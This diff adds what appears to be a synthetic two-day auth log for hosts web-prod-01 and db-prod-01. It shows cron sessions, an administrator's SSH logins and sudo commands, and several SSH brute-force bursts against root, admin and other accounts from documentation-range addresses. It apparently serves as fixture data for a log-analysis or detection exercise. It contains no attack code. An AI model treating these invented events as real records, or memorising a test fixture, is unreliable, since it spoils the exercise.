@@ -1,0 +1,525 @@
+2026-03-10T00:17:01.083000+00:00 web-prod-01 CRON[27246]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T00:17:01.454000+00:00 db-prod-01 CRON[29861]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T00:17:02.083000+00:00 web-prod-01 CRON[27246]: pam_unix(cron:session): session closed for user root
+2026-03-10T00:17:02.454000+00:00 db-prod-01 CRON[29861]: pam_unix(cron:session): session closed for user root
+2026-03-10T01:17:01.235000+00:00 web-prod-01 CRON[22895]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T01:17:01.959000+00:00 db-prod-01 CRON[28480]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T01:17:02.235000+00:00 web-prod-01 CRON[22895]: pam_unix(cron:session): session closed for user root
+2026-03-10T01:17:02.959000+00:00 db-prod-01 CRON[28480]: pam_unix(cron:session): session closed for user root
+2026-03-10T02:17:01.630000+00:00 web-prod-01 CRON[20791]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T02:17:01.751000+00:00 db-prod-01 CRON[28074]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T02:17:02.630000+00:00 web-prod-01 CRON[20791]: pam_unix(cron:session): session closed for user root
+2026-03-10T02:17:02.751000+00:00 db-prod-01 CRON[28074]: pam_unix(cron:session): session closed for user root
+2026-03-10T03:17:01.254000+00:00 db-prod-01 CRON[22704]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T03:17:01.303000+00:00 web-prod-01 CRON[28455]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T03:17:02.254000+00:00 db-prod-01 CRON[22704]: pam_unix(cron:session): session closed for user root
+2026-03-10T03:17:02.303000+00:00 web-prod-01 CRON[28455]: pam_unix(cron:session): session closed for user root
+2026-03-10T04:17:01.259000+00:00 web-prod-01 CRON[25080]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T04:17:01.925000+00:00 db-prod-01 CRON[20006]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T04:17:02.259000+00:00 web-prod-01 CRON[25080]: pam_unix(cron:session): session closed for user root
+2026-03-10T04:17:02.925000+00:00 db-prod-01 CRON[20006]: pam_unix(cron:session): session closed for user root
+2026-03-10T05:17:01.045000+00:00 db-prod-01 CRON[21008]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T05:17:01.654000+00:00 web-prod-01 CRON[29598]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T05:17:02.045000+00:00 db-prod-01 CRON[21008]: pam_unix(cron:session): session closed for user root
+2026-03-10T05:17:02.654000+00:00 web-prod-01 CRON[29598]: pam_unix(cron:session): session closed for user root
+2026-03-10T06:17:01.544000+00:00 db-prod-01 CRON[20413]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T06:17:01.950000+00:00 web-prod-01 CRON[25122]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T06:17:02.544000+00:00 db-prod-01 CRON[20413]: pam_unix(cron:session): session closed for user root
+2026-03-10T06:17:02.950000+00:00 web-prod-01 CRON[25122]: pam_unix(cron:session): session closed for user root
+2026-03-10T07:12:56.243265+00:00 web-prod-01 sshd[4164]: Accepted publickey for rahul.verma from 10.10.2.22 port 50188 ssh2: ED25519 SHA256:q2Xh8kz0VtYwqk1mXbq7Q5dD3m8Yc1R0sLx4c9Hn1aE
+2026-03-10T07:12:56.323265+00:00 web-prod-01 sshd[4164]: pam_unix(sshd:session): session opened for user rahul.verma(uid=1001) by rahul.verma(uid=0)
+2026-03-10T07:14:00.243265+00:00 web-prod-01 sudo: rahul.verma : TTY=pts/0 ; PWD=/home/rahul.verma ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+2026-03-10T07:17:01.415000+00:00 db-prod-01 CRON[23041]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T07:17:01.750000+00:00 web-prod-01 CRON[20029]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T07:17:02.415000+00:00 db-prod-01 CRON[23041]: pam_unix(cron:session): session closed for user root
+2026-03-10T07:17:02.750000+00:00 web-prod-01 CRON[20029]: pam_unix(cron:session): session closed for user root
+2026-03-10T07:27:48.243265+00:00 web-prod-01 sshd[4164]: pam_unix(sshd:session): session closed for user rahul.verma
+2026-03-10T08:17:01.243000+00:00 db-prod-01 CRON[22608]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T08:17:01.765000+00:00 web-prod-01 CRON[20553]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T08:17:02.243000+00:00 db-prod-01 CRON[22608]: pam_unix(cron:session): session closed for user root
+2026-03-10T08:17:02.765000+00:00 web-prod-01 CRON[20553]: pam_unix(cron:session): session closed for user root
+2026-03-10T08:59:29.171297+00:00 web-prod-01 sshd[5890]: Accepted publickey for rahul.verma from 10.10.2.22 port 52598 ssh2: ED25519 SHA256:q2Xh8kz0VtYwqk1mXbq7Q5dD3m8Yc1R0sLx4c9Hn1aE
+2026-03-10T08:59:29.251297+00:00 web-prod-01 sshd[5890]: pam_unix(sshd:session): session opened for user rahul.verma(uid=1001) by rahul.verma(uid=0)
+2026-03-10T08:59:50.171297+00:00 web-prod-01 sudo: rahul.verma : TTY=pts/0 ; PWD=/home/rahul.verma ; USER=root ; COMMAND=/usr/bin/apt update
+2026-03-10T09:08:38.171297+00:00 web-prod-01 sshd[5890]: pam_unix(sshd:session): session closed for user rahul.verma
+2026-03-10T09:17:01.059000+00:00 db-prod-01 CRON[21718]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T09:17:01.226000+00:00 web-prod-01 CRON[22447]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T09:17:02.059000+00:00 db-prod-01 CRON[21718]: pam_unix(cron:session): session closed for user root
+2026-03-10T09:17:02.226000+00:00 web-prod-01 CRON[22447]: pam_unix(cron:session): session closed for user root
+2026-03-10T09:39:35.211342+00:00 web-prod-01 sshd[5693]: Accepted publickey for rahul.verma from 10.10.2.22 port 51569 ssh2: ED25519 SHA256:q2Xh8kz0VtYwqk1mXbq7Q5dD3m8Yc1R0sLx4c9Hn1aE
+2026-03-10T09:39:35.291342+00:00 web-prod-01 sshd[5693]: pam_unix(sshd:session): session opened for user rahul.verma(uid=1001) by rahul.verma(uid=0)
+2026-03-10T09:40:13.211342+00:00 web-prod-01 sudo: rahul.verma : TTY=pts/0 ; PWD=/home/rahul.verma ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+2026-03-10T09:49:11.211342+00:00 web-prod-01 sshd[5693]: pam_unix(sshd:session): session closed for user rahul.verma
+2026-03-10T09:57:41.398440+00:00 db-prod-01 sshd[5811]: Accepted publickey for rahul.verma from 10.10.2.22 port 51318 ssh2: ED25519 SHA256:q2Xh8kz0VtYwqk1mXbq7Q5dD3m8Yc1R0sLx4c9Hn1aE
+2026-03-10T09:57:41.478440+00:00 db-prod-01 sshd[5811]: pam_unix(sshd:session): session opened for user rahul.verma(uid=1001) by rahul.verma(uid=0)
+2026-03-10T09:58:23.398440+00:00 db-prod-01 sudo: rahul.verma : TTY=pts/0 ; PWD=/home/rahul.verma ; USER=root ; COMMAND=/usr/bin/systemctl status postgresql
+2026-03-10T10:06:32.398440+00:00 db-prod-01 sshd[5811]: pam_unix(sshd:session): session closed for user rahul.verma
+2026-03-10T10:17:01.012000+00:00 db-prod-01 CRON[29026]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T10:17:01.297000+00:00 web-prod-01 CRON[27081]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T10:17:02.012000+00:00 db-prod-01 CRON[29026]: pam_unix(cron:session): session closed for user root
+2026-03-10T10:17:02.297000+00:00 web-prod-01 CRON[27081]: pam_unix(cron:session): session closed for user root
+2026-03-10T11:07:48.689150+00:00 db-prod-01 sshd[7694]: Accepted publickey for rahul.verma from 10.10.2.22 port 54313 ssh2: ED25519 SHA256:q2Xh8kz0VtYwqk1mXbq7Q5dD3m8Yc1R0sLx4c9Hn1aE
+2026-03-10T11:07:48.769150+00:00 db-prod-01 sshd[7694]: pam_unix(sshd:session): session opened for user rahul.verma(uid=1001) by rahul.verma(uid=0)
+2026-03-10T11:08:42.689150+00:00 db-prod-01 sudo: rahul.verma : TTY=pts/0 ; PWD=/home/rahul.verma ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+2026-03-10T11:17:01.427000+00:00 web-prod-01 CRON[28399]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T11:17:01.672000+00:00 db-prod-01 CRON[23231]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T11:17:02.427000+00:00 web-prod-01 CRON[28399]: pam_unix(cron:session): session closed for user root
+2026-03-10T11:17:02.672000+00:00 db-prod-01 CRON[23231]: pam_unix(cron:session): session closed for user root
+2026-03-10T11:22:15.689150+00:00 db-prod-01 sshd[7694]: pam_unix(sshd:session): session closed for user rahul.verma
+2026-03-10T11:58:22.381777+00:00 db-prod-01 sshd[4141]: Accepted publickey for rahul.verma from 10.10.2.22 port 53805 ssh2: ED25519 SHA256:q2Xh8kz0VtYwqk1mXbq7Q5dD3m8Yc1R0sLx4c9Hn1aE
+2026-03-10T11:58:22.461777+00:00 db-prod-01 sshd[4141]: pam_unix(sshd:session): session opened for user rahul.verma(uid=1001) by rahul.verma(uid=0)
+2026-03-10T11:58:57.381777+00:00 db-prod-01 sudo: rahul.verma : TTY=pts/0 ; PWD=/home/rahul.verma ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+2026-03-10T12:09:05.381777+00:00 db-prod-01 sshd[4141]: pam_unix(sshd:session): session closed for user rahul.verma
+2026-03-10T12:17:01.145000+00:00 db-prod-01 CRON[26769]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T12:17:01.372000+00:00 web-prod-01 CRON[20782]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T12:17:02.145000+00:00 db-prod-01 CRON[26769]: pam_unix(cron:session): session closed for user root
+2026-03-10T12:17:02.372000+00:00 web-prod-01 CRON[20782]: pam_unix(cron:session): session closed for user root
+2026-03-10T13:17:01.135000+00:00 web-prod-01 CRON[28001]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T13:17:01.204000+00:00 db-prod-01 CRON[28491]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T13:17:02.135000+00:00 web-prod-01 CRON[28001]: pam_unix(cron:session): session closed for user root
+2026-03-10T13:17:02.204000+00:00 db-prod-01 CRON[28491]: pam_unix(cron:session): session closed for user root
+2026-03-10T14:17:01.232000+00:00 web-prod-01 CRON[20746]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T14:17:01.622000+00:00 db-prod-01 CRON[28305]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T14:17:02.232000+00:00 web-prod-01 CRON[20746]: pam_unix(cron:session): session closed for user root
+2026-03-10T14:17:02.622000+00:00 db-prod-01 CRON[28305]: pam_unix(cron:session): session closed for user root
+2026-03-10T15:17:01.022000+00:00 web-prod-01 CRON[20891]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T15:17:01.663000+00:00 db-prod-01 CRON[26803]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T15:17:02.022000+00:00 web-prod-01 CRON[20891]: pam_unix(cron:session): session closed for user root
+2026-03-10T15:17:02.663000+00:00 db-prod-01 CRON[26803]: pam_unix(cron:session): session closed for user root
+2026-03-10T15:37:22.648104+00:00 web-prod-01 sshd[4421]: Invalid user test from 198.51.100.11 port 44221
+2026-03-10T15:37:23.548104+00:00 web-prod-01 sshd[4421]: Failed password for invalid user test from 198.51.100.11 port 44221 ssh2
+2026-03-10T15:37:26.648104+00:00 web-prod-01 sshd[2124]: Invalid user git from 198.51.100.11 port 41126
+2026-03-10T15:37:27.548104+00:00 web-prod-01 sshd[2124]: Failed password for invalid user git from 198.51.100.11 port 41126 ssh2
+2026-03-10T15:37:29.648104+00:00 web-prod-01 sshd[8895]: Invalid user oracle from 198.51.100.11 port 43289
+2026-03-10T15:37:30.548104+00:00 web-prod-01 sshd[8895]: Failed password for invalid user oracle from 198.51.100.11 port 43289 ssh2
+2026-03-10T15:37:34.648104+00:00 web-prod-01 sshd[4677]: Failed password for root from 198.51.100.11 port 42578 ssh2
+2026-03-10T15:37:39.648104+00:00 web-prod-01 sshd[6925]: Invalid user test from 198.51.100.11 port 45674
+2026-03-10T15:37:40.548104+00:00 web-prod-01 sshd[6925]: Failed password for invalid user test from 198.51.100.11 port 45674 ssh2
+2026-03-10T15:37:44.648104+00:00 web-prod-01 sshd[7675]: Failed password for root from 198.51.100.11 port 60768 ssh2
+2026-03-10T15:37:46.648104+00:00 web-prod-01 sshd[7714]: Invalid user git from 198.51.100.11 port 30418
+2026-03-10T15:37:47.548104+00:00 web-prod-01 sshd[7714]: Failed password for invalid user git from 198.51.100.11 port 30418 ssh2
+2026-03-10T15:37:52.648104+00:00 web-prod-01 sshd[7936]: Invalid user ubuntu from 198.51.100.11 port 45324
+2026-03-10T15:37:53.548104+00:00 web-prod-01 sshd[7936]: Failed password for invalid user ubuntu from 198.51.100.11 port 45324 ssh2
+2026-03-10T16:17:01.002000+00:00 web-prod-01 CRON[29291]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T16:17:01.832000+00:00 db-prod-01 CRON[22861]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T16:17:02.002000+00:00 web-prod-01 CRON[29291]: pam_unix(cron:session): session closed for user root
+2026-03-10T16:17:02.832000+00:00 db-prod-01 CRON[22861]: pam_unix(cron:session): session closed for user root
+2026-03-10T16:56:48.819791+00:00 web-prod-01 sshd[8240]: Invalid user git from 198.51.100.99 port 53816
+2026-03-10T16:56:49.719791+00:00 web-prod-01 sshd[8240]: Failed password for invalid user git from 198.51.100.99 port 53816 ssh2
+2026-03-10T16:56:53.819791+00:00 web-prod-01 sshd[7440]: Invalid user git from 198.51.100.99 port 34321
+2026-03-10T16:56:54.719791+00:00 web-prod-01 sshd[7440]: Failed password for invalid user git from 198.51.100.99 port 34321 ssh2
+2026-03-10T16:56:56.819791+00:00 web-prod-01 sshd[4019]: Invalid user admin from 198.51.100.99 port 43482
+2026-03-10T16:56:57.719791+00:00 web-prod-01 sshd[4019]: Failed password for invalid user admin from 198.51.100.99 port 43482 ssh2
+2026-03-10T16:56:58.819791+00:00 web-prod-01 sshd[2277]: Invalid user admin from 198.51.100.99 port 32256
+2026-03-10T16:56:59.719791+00:00 web-prod-01 sshd[2277]: Failed password for invalid user admin from 198.51.100.99 port 32256 ssh2
+2026-03-10T17:17:01.363000+00:00 web-prod-01 CRON[24976]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T17:17:01.520000+00:00 db-prod-01 CRON[25068]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T17:17:02.363000+00:00 web-prod-01 CRON[24976]: pam_unix(cron:session): session closed for user root
+2026-03-10T17:17:02.520000+00:00 db-prod-01 CRON[25068]: pam_unix(cron:session): session closed for user root
+2026-03-10T18:17:01.065000+00:00 db-prod-01 CRON[24919]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T18:17:01.108000+00:00 web-prod-01 CRON[28570]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T18:17:02.065000+00:00 db-prod-01 CRON[24919]: pam_unix(cron:session): session closed for user root
+2026-03-10T18:17:02.108000+00:00 web-prod-01 CRON[28570]: pam_unix(cron:session): session closed for user root
+2026-03-10T18:58:36.990263+00:00 web-prod-01 sshd[2818]: Invalid user ubuntu from 198.51.100.180 port 38693
+2026-03-10T18:58:37.890263+00:00 web-prod-01 sshd[2818]: Failed password for invalid user ubuntu from 198.51.100.180 port 38693 ssh2
+2026-03-10T18:58:40.990263+00:00 web-prod-01 sshd[3679]: Failed password for root from 198.51.100.180 port 49297 ssh2
+2026-03-10T18:58:42.990263+00:00 web-prod-01 sshd[5471]: Invalid user test from 198.51.100.180 port 47115
+2026-03-10T18:58:43.890263+00:00 web-prod-01 sshd[5471]: Failed password for invalid user test from 198.51.100.180 port 47115 ssh2
+2026-03-10T18:58:44.990263+00:00 web-prod-01 sshd[4102]: Invalid user test from 198.51.100.180 port 48520
+2026-03-10T18:58:45.890263+00:00 web-prod-01 sshd[4102]: Failed password for invalid user test from 198.51.100.180 port 48520 ssh2
+2026-03-10T18:58:48.990263+00:00 web-prod-01 sshd[8224]: Failed password for root from 198.51.100.180 port 54118 ssh2
+2026-03-10T18:58:52.990263+00:00 web-prod-01 sshd[6126]: Invalid user git from 198.51.100.180 port 61200
+2026-03-10T18:58:53.890263+00:00 web-prod-01 sshd[6126]: Failed password for invalid user git from 198.51.100.180 port 61200 ssh2
+2026-03-10T19:17:01.365000+00:00 web-prod-01 CRON[28750]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T19:17:01.640000+00:00 db-prod-01 CRON[20794]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T19:17:02.365000+00:00 web-prod-01 CRON[28750]: pam_unix(cron:session): session closed for user root
+2026-03-10T19:17:02.640000+00:00 db-prod-01 CRON[20794]: pam_unix(cron:session): session closed for user root
+2026-03-10T20:17:01.229000+00:00 web-prod-01 CRON[26770]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T20:17:01.910000+00:00 db-prod-01 CRON[27830]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T20:17:02.229000+00:00 web-prod-01 CRON[26770]: pam_unix(cron:session): session closed for user root
+2026-03-10T20:17:02.910000+00:00 db-prod-01 CRON[27830]: pam_unix(cron:session): session closed for user root
+2026-03-10T20:21:04.020832+00:00 web-prod-01 sshd[7100]: Invalid user ubuntu from 198.51.100.45 port 35098
+2026-03-10T20:21:04.920832+00:00 web-prod-01 sshd[7100]: Failed password for invalid user ubuntu from 198.51.100.45 port 35098 ssh2
+2026-03-10T20:21:06.020832+00:00 web-prod-01 sshd[3184]: Invalid user oracle from 198.51.100.45 port 32157
+2026-03-10T20:21:06.920832+00:00 web-prod-01 sshd[3184]: Failed password for invalid user oracle from 198.51.100.45 port 32157 ssh2
+2026-03-10T20:21:10.020832+00:00 web-prod-01 sshd[2873]: Invalid user admin from 198.51.100.45 port 40604
+2026-03-10T20:21:10.920832+00:00 web-prod-01 sshd[2873]: Failed password for invalid user admin from 198.51.100.45 port 40604 ssh2
+2026-03-10T20:21:12.020832+00:00 web-prod-01 sshd[7740]: Invalid user oracle from 198.51.100.45 port 31883
+2026-03-10T20:21:12.920832+00:00 web-prod-01 sshd[7740]: Failed password for invalid user oracle from 198.51.100.45 port 31883 ssh2
+2026-03-10T20:21:14.020832+00:00 web-prod-01 sshd[3133]: Invalid user admin from 198.51.100.45 port 32794
+2026-03-10T20:21:14.920832+00:00 web-prod-01 sshd[3133]: Failed password for invalid user admin from 198.51.100.45 port 32794 ssh2
+2026-03-10T21:17:01.597000+00:00 web-prod-01 CRON[24934]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T21:17:01.732000+00:00 db-prod-01 CRON[28821]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T21:17:02.597000+00:00 web-prod-01 CRON[24934]: pam_unix(cron:session): session closed for user root
+2026-03-10T21:17:02.732000+00:00 db-prod-01 CRON[28821]: pam_unix(cron:session): session closed for user root
+2026-03-10T22:17:01.006000+00:00 db-prod-01 CRON[26146]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T22:17:01.603000+00:00 web-prod-01 CRON[22190]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T22:17:02.006000+00:00 db-prod-01 CRON[26146]: pam_unix(cron:session): session closed for user root
+2026-03-10T22:17:02.603000+00:00 web-prod-01 CRON[22190]: pam_unix(cron:session): session closed for user root
+2026-03-10T23:17:01.209000+00:00 web-prod-01 CRON[26000]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T23:17:01.864000+00:00 db-prod-01 CRON[27154]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-10T23:17:02.209000+00:00 web-prod-01 CRON[26000]: pam_unix(cron:session): session closed for user root
+2026-03-10T23:17:02.864000+00:00 db-prod-01 CRON[27154]: pam_unix(cron:session): session closed for user root
+2026-03-11T00:17:01.175000+00:00 db-prod-01 CRON[26214]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T00:17:01.633000+00:00 web-prod-01 CRON[20507]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T00:17:02.175000+00:00 db-prod-01 CRON[26214]: pam_unix(cron:session): session closed for user root
+2026-03-11T00:17:02.633000+00:00 web-prod-01 CRON[20507]: pam_unix(cron:session): session closed for user root
+2026-03-11T01:17:01.807000+00:00 web-prod-01 CRON[26765]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T01:17:01.905000+00:00 db-prod-01 CRON[23826]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+2026-03-11T01:17:02.807000+00:00 web-prod-01 CRON[26765]: pam_unix(cron:session): session closed for user root
+2026-03-11T01:17:02.905000+00:00 db-prod-01 CRON[23826]: pam_unix(cron:session): session closed for user root
+2026-03-11T02:10:07.864000+00:00 web-prod-01 sshd[6752]: Failed password for root from 198.51.100.77 port 47377 ssh2
+2026-03-11T02:10:14.587000+00:00 web-prod-01 sshd[3838]: Failed password for root from 198.51.100.77 port 49889 ssh2
+2026-03-11T02:10:21.907000+00:00 web-prod-01 sshd[6317]: Failed password for root from 198.51.100.77 port 44346 ssh2
+2026-03-11T02:10:29.209000+00:00 web-prod-01 sshd[5785]: Failed password for root from 198.51.100.77 port 43894 ssh2
+2026-03-11T02:10:36.045000+00:00 web-prod-01 sshd[3059]: Failed password for root from 198.51.100.77 port 34515 ssh2
+2026-03-11T02:10:43.844000+00:00 web-prod-01 sshd[3582]: Failed password for root from 198.51.100.77 port 60746 ssh2
+2026-03-11T02:10:51.495000+00:00 web-prod-01 sshd[7904]: Failed password for root from 198.51.100.77 port 44810 ssh2
+2026-03-11T02:10:58.294000+00:00 web-prod-01 sshd[4892]: Failed password for root from 198.51.100.77 port 57085 ssh2
+2026-03-11T02:11:05.752000+00:00 web-prod-01 sshd[4411]: Failed password for root from 198.51.100.77 port 38202 ssh2
+2026-03-11T02:11:13.213000+00:00 web-prod-01 sshd[4906]: Failed password for root from 198.51.100.77 port 45103 ssh2
+2026-03-11T02:11:20.260000+00:00 web-prod-01 sshd[7768]: Failed password for root from 198.51.100.77 port 54651 ssh2
+2026-03-11T02:11:27.279000+00:00 web-prod-01 sshd[5490]: Failed password for root from 198.51.100.77 port 42182 ssh2
+2026-03-11T02:11:34.765000+00:00 web-prod-01 sshd[2022]: Failed password for root from 198.51.100.77 port 48429 ssh2
+2026-03-11T02:11:41.998000+00:00 web-prod-01 sshd[4006]: Failed password for root from 198.51.100.77 port 49780 ssh2
+2026-03-11T02:11:49.154000+00:00 web-prod-01 sshd[5928]: Failed password for root from 198.51.100.77 port 61779 ssh2
+2026-03-11T02:11:56.531000+00:00 web-prod-01 sshd[7106]: Failed password for root from 198.51.100.77 port 35598 ssh2
+2026-03-11T02:12:03.773000+00:00 web-prod-01 sshd[3251]: Failed password for root from 198.51.100.77 port 49868 ssh2
+2026-03-11T02:12:11.061000+00:00 web-prod-01 sshd[2467]: Failed password for root from 198.51.100.77 port 35588 ssh2
+2026-03-11T02:12:18.717000+00:00 web-prod-01 sshd[4659]: Failed password for root from 198.51.100.77 port 39201 ssh2
+2026-03-11T02:12:26.303000+00:00 web-prod-01 sshd[8810]: Failed password for root from 198.51.100.77 port 52619 ssh2
+2026-03-11T02:12:34.099000+00:00 web-prod-01 sshd[6771]: Failed password for root from 198.51.100.77 port 30982 ssh2
+2026-03-11T02:12:40.622000+00:00 web-prod-01 sshd[3718]: Failed password for root from 198.51.100.77 port 34718 ssh2
+2026-03-11T02:12:47.722000+00:00 web-prod-01 sshd[4048]: Failed password for root from 198.51.100.77 port 36652 ssh2
+2026-03-11T02:12:55.406000+00:00 web-prod-01 sshd[3169]: Failed password for root from 198.51.100.77 port 45311 ssh2
+2026-03-11T02:13:02.286000+00:00 web-prod-01 sshd[8359]: Failed password for root from 198.51.100.77 port 59619 ssh2
+2026-03-11T02:13:09.495000+00:00 web-prod-01 sshd[8429]: Failed password for root from 198.51.100.77 port 40005 ssh2
+2026-03-11T02:13:16.422000+00:00 web-prod-01 sshd[5297]: Failed password for root from 198.51.100.77 port 41004 ssh2
+2026-03-11T02:13:24.170000+00:00 web-prod-01 sshd[7636]: Failed password for root from 198.51.100.77 port 35924 ssh2
+2026-03-11T02:13:31.793000+00:00 web-prod-01 sshd[8455]: Failed password for root from 198.51.100.77 port 49467 ssh2
+2026-03-11T02:13:38.697000+00:00 web-prod-01 sshd[6050]: Failed password for root from 198.51.100.77 port 43965 ssh2
+2026-03-11T02:13:45.584000+00:00 web-prod-01 sshd[2644]: Invalid user admin from 198.51.100.77 port 58743
+2026-03-11T02:13:46.284000+00:00 web-prod-01 sshd[2644]: Failed password for invalid user admin from 198.51.100.77 port 58743 ssh2
+2026-03-11T02:13:52.323000+00:00 web-prod-01 sshd[6547]: Invalid user admin from 198.51.100.77 port 37760
+2026-03-11T02:13:53.023000+00:00 web-prod-01 sshd[6547]: Failed password for invalid user admin from 198.51.100.77 port 37760 ssh2
+2026-03-11T02:13:59.364000+00:00 web-prod-01 sshd[5432]: Invalid user admin from 198.51.100.77 port 45346
+2026-03-11T02:14:00.064000+00:00 web-prod-01 sshd[5432]: Failed password for invalid user admin from 198.51.100.77 port 45346 ssh2
+2026-03-11T02:14:06.149000+00:00 web-prod-01 sshd[5876]: Invalid user admin from 198.51.100.77 port 62314
+2026-03-11T02:14:06.849000+00:00 web-prod-01 sshd[5876]: Failed password for invalid user admin from 198.51.100.77 port 62314 ssh2
+2026-03-11T02:14:13.790000+00:00 web-prod-01 sshd[2478]: Invalid user admin from 198.51.100.77 port 61743
+2026-03-11T02:14:14.490000+00:00 web-prod-01 sshd[2478]: Failed password for invalid user admin from 198.51.100.77 port 61743 ssh2
+2026-03-11T02:14:21.246000+00:00 web-prod-01 sshd[3183]: Invalid user admin from 198.51.100.77 port 62202
+2026-03-11T02:14:21.946000+00:00 web-prod-01 sshd[3183]: Failed password for invalid user admin from 198.51.100.77 port 62202 ssh2
+2026-03-11T02:14:28.250000+00:00 web-prod-01 sshd[6081]: Invalid user admin from 198.51.100.77 port 40788
+2026-03-11T02:14:28.950000+00:00 web-prod-01 sshd[6081]: Failed password for invalid user admin from 198.51.100.77 port 40788 ssh2
+2026-03-11T02:14:35.854000+00:00 web-prod-01 sshd[6911]: Invalid user admin from 198.51.100.77 port 30432
+2026-03-11T02:14:36.554000+00:00 web-prod-01 sshd[6911]: Failed password for invalid user admin from 198.51.100.77 port 30432 ssh2
+2026-03-11T02:14:42.682000+00:00 web-prod-01 sshd[8887]: Invalid user admin from 198.51.100.77 port 51016
+2026-03-11T02:14:43.382000+00:00 web-prod-01 sshd[8887]: Failed password for invalid user admin from 198.51.100.77 port 51016 ssh2
+2026-03-11T02:14:50.140000+00:00 web-prod-01 sshd[7700]: Invalid user admin from 198.51.100.77 port 62611
+2026-03-11T02:14:50.840000+00:00 web-prod-01 sshd[7700]: Failed password for invalid user admin from 198.51.100.77 port 62611 ssh2
+2026-03-11T02:14:57.247000+00:00 web-prod-01 sshd[8885]: Invalid user admin from 198.51.100.77 port 60524
+2026-03-11T02:14:57.947000+00:00 web-prod-01 sshd[8885]: Failed password for invalid user admin from 198.51.100.77 port 60524 ssh2
+2026-03-11T02:15:04.514000+00:00 web-prod-01 sshd[5488]: Invalid user admin from 198.51.100.77 port 57447
+2026-03-11T02:15:05.214000+00:00 web-prod-01 sshd[5488]: Failed password for invalid user admin from 198.51.100.77 port 57447 ssh2
+2026-03-11T02:15:11.168000+00:00 web-prod-01 sshd[3478]: Invalid user admin from 198.51.100.77 port 53617
+2026-03-11T02:15:11.868000+00:00 web-prod-01 sshd[3478]: Failed password for invalid user admin from 198.51.100.77 port 53617 ssh2
+2026-03-11T02:15:17.726000+00:00 web-prod-01 sshd[2168]: Invalid user admin from 198.51.100.77 port 33006
+2026-03-11T02:15:18.426000+00:00 web-prod-01 sshd[2168]: Failed password for invalid user admin from 198.51.100.77 port 33006 ssh2
+2026-03-11T02:15:24.902000+00:00 web-prod-01 sshd[8624]: Invalid user admin from 198.51.100.77 port 36158
+2026-03-11T02:15:25.602000+00:00 web-prod-01 sshd[8624]: Failed password for invalid user admin from 198.51.100.77 port 36158 ssh2
+2026-03-11T02:15:32.447000+00:00 web-prod-01 sshd[5966]: Invalid user admin from 198.51.100.77 port 61763
